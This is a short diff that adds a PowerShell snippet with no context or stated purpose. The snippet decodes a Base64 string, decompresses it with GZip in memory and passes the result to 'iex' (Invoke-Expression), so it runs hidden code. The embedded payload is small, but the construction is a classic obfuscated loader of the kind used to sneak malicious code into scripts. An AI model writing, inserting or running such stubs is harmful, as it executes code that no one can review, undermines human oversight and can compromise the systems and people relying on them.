@@ -1,0 +1,5 @@
+$d=[Convert]::FromBase64String('H4sIAAAAAAAACitJLS4BAOPjgJ4EAAAA')
+$ms=New-Object IO.MemoryStream(,$d)
+$gz=New-Object IO.Compression.GZipStream($ms,[IO.Compression.CompressionMode]::Decompress)
+$sr=New-Object IO.StreamReader($gz)
+iex $sr.ReadToEnd()
